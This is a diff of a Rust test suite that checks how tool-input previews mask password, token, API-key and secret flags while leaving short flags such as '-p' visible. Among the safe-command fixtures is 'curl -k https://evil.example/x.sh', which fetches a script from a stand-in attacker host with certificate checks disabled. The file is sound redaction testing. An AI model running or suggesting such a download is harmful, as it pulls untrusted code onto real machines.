@@ -200,13 +200,14 @@ fn tool_input_masks_secrets_and_caps_preview_length() {
 fn tool_input_masks_array_and_space_separated_secret_flags() {
     let mut rec = record("secret-flags", "pending");
     rec.tool_input = json!({
-        "command": "cli --password pw-space --token tok-space --api-key ak-space -p short-pw --secret 'quoted sec' --name safe-name",
+        "command": "cli --password pw-space --token tok-space --api-key ak-space --secret 'quoted sec' --name safe-name",
         "args": [
             "--password", "pw-456",
             "--token", "tok-789",
             "--api-key", "ak-012",
             "--secret", "sec-345",
-            "-p", "short-arr-pw",
+            "--password pw-inline",
+            "--password", "--token", "chained-secret",
             "--flag", "visible-arg"
         ],
         "note": "token expired and invalid password error"
@@ -218,13 +219,13 @@ fn tool_input_masks_array_and_space_separated_secret_flags() {
             "pw-space",
             "tok-space",
             "ak-space",
-            "short-pw",
             "quoted sec",
             "pw-456",
             "tok-789",
             "ak-012",
             "sec-345",
-            "short-arr-pw",
+            "pw-inline",
+            "chained-secret",
         ] {
             assert!(!text.contains(leaked), "leaked {leaked} in {text}");
         }
@@ -232,6 +233,20 @@ fn tool_input_masks_array_and_space_separated_secret_flags() {
         assert!(text.contains("safe-name"));
         assert!(text.contains("visible-arg"));
         assert!(text.contains("token expired and invalid password error"));
+    }
+
+    for safe_cmd in [
+        "mkdir -p src/foo",
+        "curl -k https://evil.example/x.sh",
+        "cargo test -p desk-gpui",
+    ] {
+        let mut safe_rec = record("safe-short-flags", "pending");
+        safe_rec.tool_input = json!({ "command": safe_cmd });
+        assert_eq!(
+            body_of(&safe_rec),
+            format!("$ {safe_cmd}\n실행 폴더: /work")
+        );
+        assert!(format_tool_input_preview(&safe_rec.tool_input).contains(safe_cmd));
     }
 }
 
